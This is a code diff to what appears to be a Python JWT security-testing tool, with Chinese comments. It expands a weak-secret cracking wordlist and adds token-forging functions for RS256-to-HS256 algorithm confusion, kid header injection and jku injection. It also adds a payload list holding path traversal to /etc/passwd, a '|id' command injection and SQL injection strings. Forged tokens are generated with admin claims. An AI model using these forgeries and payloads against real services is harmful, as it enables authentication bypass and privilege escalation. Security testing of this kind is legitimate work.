@@ -24,11 +24,35 @@ from typing import Any, Iterable, Mapping, Optional
 
 #: 内置弱密钥字典（按常见程度排序）。用户可追加，但默认集必须小且快。
 DEFAULT_WEAK_KEYS: tuple[str, ...] = (
-    "secret", "password", "123456", "12345678", "admin", "key", "jwt", "token",
-    "changeme", "test", "test123", "deepseek", "sentinel", "sentinel-x", "secretkey",
-    "mysecret", "supersecret", "qwerty", "letmein", "welcome", "abc123", "jwtsecret",
-    "your-256-bit-secret", "HS256", "hmac", "s3cr3t", "passw0rd", "default", "private",
-    "signature", "api", "app", "dev", "prod", "root", "toor", "1234567890", "password1",
+    # 通用弱口令
+    "secret", "password", "123456", "12345678", "123456789", "1234567890",
+    "admin", "admin123", "administrator", "root", "toor", "guest", "test",
+    "test123", "test1234", "qwerty", "qwerty123", "letmein", "welcome",
+    "changeme", "changeit", "default", "passw0rd", "password1", "password123",
+    "p@ssw0rd", "iloveyou", "monkey", "dragon", "sunshine", "princess",
+    # 框架/库默认
+    "jwt", "jwtsecret", "jwt-secret", "jwt_secret", "jwtkey", "jwt-key",
+    "secretkey", "secret-key", "secret_key", "mysecret", "my-secret",
+    "supersecret", "super-secret", "s3cr3t", "s3cret", "hmac", "hs256",
+    "your-256-bit-secret", "your_jwt_secret", "signature", "signingkey",
+    "signing-key", "private", "privatekey", "private-key", "public",
+    "token", "tokenkey", "token-key", "auth", "authkey", "auth-key",
+    "session", "sessionkey", "session-key", "cookie", "cookiekey",
+    # 产品/项目
+    "sentinel", "sentinel-x", "sentinelx", "deepseek", "openai", "django",
+    "flask", "spring", "springboot", "express", "koa", "laravel", "rails",
+    "node", "nodejs", "python", "java", "golang", "php", "aspnet",
+    # 环境/占位
+    "dev", "develop", "development", "prod", "production", "stage", "staging",
+    "local", "localhost", "demo", "example", "sample", "placeholder",
+    "your-secret", "your_secret", "your-secret-key", "replace-me", "changeme123",
+    # 数字/年份
+    "000000", "111111", "888888", "666666", "123123", "112233", "abc123",
+    "abc123456", "a123456", "123qwe", "qwe123", "1q2w3e4r", "zxcvbnm",
+    "2023", "2024", "2025", "2026", "2020", "2019", "2018",
+    # 常见拼接
+    "admin@123", "admin123456", "root123", "root@123", "test@123",
+    "P@ssw0rd!", "Passw0rd!", "Secret123", "secret123", "Secret@123",
 )
 
 #: JWT 结构匹配：三段 base64url，头两段以 eyJ 开头（{"）。
@@ -149,6 +173,63 @@ def forge_hmac(token: str, key: str, *, alg: str = "HS256",
     return f"{signing_input}.{sign_hmac(signing_input, key, alg)}"
 
 
+def forge_rs_hs(token: str, public_key: str | bytes, *,
+                claims_patch: Optional[Mapping[str, Any]] = None) -> str:
+    """RS256→HS256 算法混淆：用公钥内容作为 HMAC 密钥重签。
+
+    服务端若只校验"签名算法来自 token 头"且用同一密钥材料验证，会错误接受。
+    需要目标公钥（PEM 或裸 key），由调用方提供。
+    """
+    parts = parse(token)
+    pem = public_key.encode("utf-8") if isinstance(public_key, str) else bytes(public_key)
+    header = {**parts.header, "alg": "HS256"}
+    claims = {**parts.claims, **(dict(claims_patch or {}))}
+    signing_input = f"{_encode_segment(header)}.{_encode_segment(claims)}"
+    signature = b64url_encode(
+        hmac.new(pem, signing_input.encode("ascii"), hashlib.sha256).digest()
+    )
+    return f"{signing_input}.{signature}"
+
+
+#: kid 注入常用取值：路径穿越、空字节、SQL/命令拼接、空 kid
+KID_PAYLOADS: tuple[str, ...] = (
+    "../../../../../../dev/null",
+    "../../../../etc/passwd",
+    "..%2f..%2f..%2fdev%2fnull",
+    "/dev/null",
+    "|id",
+    "' OR '1'='1",
+    "",
+)
+
+
+def forge_kid(token: str, kid: str, *, key: Optional[str] = None,
+              claims_patch: Optional[Mapping[str, Any]] = None) -> str:
+    """改写 kid（可选弱密钥重签）：用于验证 kid 是否参与签名校验/文件解析。"""
+    parts = parse(token)
+    header = {**parts.header, "kid": kid}
+    claims = {**parts.claims, **(dict(claims_patch or {}))}
+    if key:
+        header["alg"] = "HS256"
+    else:
+        header["alg"] = "none"
+    signing_input = f"{_encode_segment(header)}.{_encode_segment(claims)}"
+    signature = sign_hmac(signing_input, key, "HS256") if key else ""
+    return f"{signing_input}.{signature}"
+
+
+def forge_jku(token: str, jku_url: str, *, key: Optional[str] = None,
+              claims_patch: Optional[Mapping[str, Any]] = None) -> str:
+    """把 header.jku 指向外部 JWKS（用于验证服务端是否信任 token 自带 jku）。"""
+    parts = parse(token)
+    header = {**parts.header, "jku": jku_url}
+    claims = {**parts.claims, **(dict(claims_patch or {}))}
+    header["alg"] = "HS256" if key else "none"
+    signing_input = f"{_encode_segment(header)}.{_encode_segment(claims)}"
+    signature = sign_hmac(signing_input, key, "HS256") if key else ""
+    return f"{signing_input}.{signature}"
+
+
 def crack_weak_key(token: str, keys: Optional[Iterable[str]] = None,
                    *, algorithms: Iterable[str] = ("HS256", "HS384", "HS512")) -> Optional[str]:
     """离线碰撞弱密钥；命中返回密钥，未命中返回 None（不联网、不爆破）。"""
@@ -188,7 +269,9 @@ def _claims_epoch(claims: Mapping[str, Any], name: str) -> Optional[int]:
 
 
 def analyze(token: str, *, weak_keys: Optional[Iterable[str]] = None,
-            now: Optional[float] = None) -> dict[str, Any]:
+            now: Optional[float] = None,
+            public_key: Optional[str | bytes] = None,
+            jku_url: Optional[str] = None) -> dict[str, Any]:
     """静态分析一个 JWT，返回结构化结果（不发起任何请求）。"""
     try:
         parts = parse(token)
@@ -212,6 +295,8 @@ def analyze(token: str, *, weak_keys: Optional[Iterable[str]] = None,
         if not parts.signature_b64:
             issues.append(_issue("empty-signature", "high", "非对称算法但签名为空",
                                  f"alg={alg} 却没有签名段，检查服务端是否强制验签"))
+        issues.append(_issue("asymmetric-algo", "medium", "非对称签名算法",
+                             f"alg={alg}；若服务端未固定算法，可尝试 RS→HS 公钥混淆（需要公钥）"))
 
     kid = parts.kid
     if kid and any(ch in kid for ch in ("..", "/", "\\", "|", "\x00")):
@@ -256,6 +341,22 @@ def analyze(token: str, *, weak_keys: Optional[Iterable[str]] = None,
         forged["hs256_privileged"] = forge_hmac(
             token, weak, claims_patch={"role": "admin", "is_admin": True, "scope": "admin"}
         )
+    if public_key:
+        try:
+            forged["rs_hs"] = forge_rs_hs(token, public_key)
+        except JwtError:
+            pass
+    if kid:
+        try:
+            forged["kid_traversal"] = forge_kid(token, KID_PAYLOADS[0], key=weak)
+            forged["kid_empty"] = forge_kid(token, "", key=weak)
+        except JwtError:
+            pass
+    if jku_url:
+        try:
+            forged["jku_inject"] = forge_jku(token, jku_url, key=weak)
+        except JwtError:
+            pass
 
     severity_rank = {"critical": 4, "high": 3, "medium": 2, "low": 1, "info": 0}
     worst = max((severity_rank.get(i["severity"], 0) for i in issues), default=0)
